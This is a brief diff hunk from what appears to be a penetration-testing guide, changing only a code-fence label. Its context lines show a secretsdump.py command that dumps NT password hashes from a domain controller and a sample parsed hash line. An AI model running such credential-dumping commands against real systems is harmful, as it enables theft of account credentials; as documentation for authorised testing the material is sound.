@@ -94,7 +94,7 @@ secretsdump.py DOMAIN/admin:pass@DC_IP | grep ':::' | cut -d: -f1,4
 
 **Output parsing:**
 
-```
+```text
 Administrator:500:aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117:::
            ^username ^RID ^LM hash                  ^NT hash
 ```
